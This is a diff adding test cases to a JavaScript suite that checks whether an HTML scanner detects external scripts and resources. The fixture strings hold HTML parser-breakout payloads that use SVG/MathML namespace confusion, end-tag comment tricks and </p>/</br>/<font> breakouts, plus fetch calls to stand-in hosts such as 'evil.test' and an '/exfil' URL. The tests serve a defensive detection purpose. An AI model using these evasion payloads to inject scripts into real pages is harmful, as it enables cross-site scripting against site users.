@@ -689,6 +689,36 @@ describe("build-budget.mjs config, glob, and linear-time parser tests", () => {
     assert.ok(foreignMore.resourceUrls.some((r) => r.url === "https://after-close-svg.evil.test/c.png"));
     assert.ok(foreignMore.inlineScripts.some((s) => s.includes("https://after-lt.evil.test/x.js")));
     assert.ok(foreignMore.inlineStyles.some((s) => s.includes('@import "https://data-quot.evil.test/a.css"')));
+
+    // End-tag quoted '>' skipping, nested elements inside foreign <style>, <font color> & </p>/</br> breakouts, and namespace-specific MathML/SVG integration points
+    const htmlBreakouts = scanHtmlDocument(
+      '</div a="><!--"><script src="https://endtag-comment.evil.test/a.js"></script>' +
+        '<style>body{}</style a="><!--"><script src="https://style-endtag.evil.test/b.js"></script>' +
+        '<svg><style><script href="https://svg-style-href.evil.test/c.js"></script><script>fetch("https://svg-style-script.evil.test/d.js")</script><foreignObject><iframe src="https://svg-style-fo.evil.test/e.html"></iframe></foreignObject></style></svg>' +
+        '<svg><font color="red"><script/>fetch("https://font-breakout.evil.test/f.js")</script></svg>' +
+        '<svg></p><script/>fetch("https://p-breakout.evil.test/g.js")</script>' +
+        '<svg></br><script/>fetch("https://br-breakout.evil.test/h.js")</script>' +
+        '<math><annotation-xml><title/><div><script src="https://math-ann.evil.test/i.js"></script></div></annotation-xml></math>' +
+        '<svg><mi><title/><div><script src="https://svg-mi.evil.test/j.js"></script></div></mi></svg>',
+    );
+    for (const u of [
+      "https://endtag-comment.evil.test/a.js",
+      "https://style-endtag.evil.test/b.js",
+      "https://svg-style-href.evil.test/c.js",
+      "https://svg-style-fo.evil.test/e.html",
+      "https://math-ann.evil.test/i.js",
+      "https://svg-mi.evil.test/j.js",
+    ]) {
+      assert.ok(htmlBreakouts.resourceUrls.some((r) => r.url === u), `Expected resource URL ${u}`);
+    }
+    for (const s of [
+      "https://svg-style-script.evil.test/d.js",
+      "https://font-breakout.evil.test/f.js",
+      "https://p-breakout.evil.test/g.js",
+      "https://br-breakout.evil.test/h.js",
+    ]) {
+      assert.ok(htmlBreakouts.inlineScripts.some((body) => body.includes(s)), `Expected inline script ${s}`);
+    }
     const ipv6Text = extractExplicitUrlsFromText('// comment\nfetch("https://[2001:db8::2]/exfil"); fetch("//proto-js.evil.test/p.js"); fetch("///triple-slash.evil.test/t.js");');
     assert.deepEqual(ipv6Text, [
       { url: "https://[2001:db8::2]/exfil", isNamespaceContext: false },
